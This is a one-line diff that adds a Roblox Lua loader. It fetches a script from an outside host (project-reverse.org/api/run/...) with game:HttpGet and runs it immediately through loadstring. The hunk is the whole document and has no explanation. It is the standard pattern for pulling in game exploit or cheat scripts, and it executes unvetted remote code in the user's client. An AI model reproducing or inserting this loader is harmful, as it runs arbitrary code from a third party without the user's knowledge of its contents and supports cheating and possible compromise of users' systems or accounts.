@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://project-reverse.org/api/run/88a379249d6943fda435cfa3d48b9da0"))()
